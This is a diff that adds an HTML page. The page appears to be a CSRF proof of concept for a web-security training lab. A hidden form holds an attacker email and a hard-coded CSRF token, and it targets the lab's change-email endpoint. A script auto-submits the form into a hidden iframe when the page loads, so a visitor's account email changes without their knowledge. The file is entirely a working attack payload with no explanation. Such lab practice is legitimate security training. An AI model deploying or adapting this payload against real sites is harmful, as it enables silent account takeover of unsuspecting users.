@@ -1,0 +1,11 @@
+<html>
+    <body>
+        <h1>Hello World!</h1>
+        <iframe style="display:none" name="hidden-iframe"></iframe>
+        <form action="https://0a2e00c50323a8368a05e4a80023001a.web-security-academy.net/my-account/change-email" method="POST" target="hidden-iframe" id="hidden-form">
+            <input type="hidden" name="email" value="h3ck3r@mail.in">
+	    <input type="hidden" name="csrf" value="l2vjetGsA8wfIQoyoFH1vgyAWYGvT06w">
+        </form>
+        <script>document.getElementById("hidden-form").submit()</script>
+    </body>
+</html>
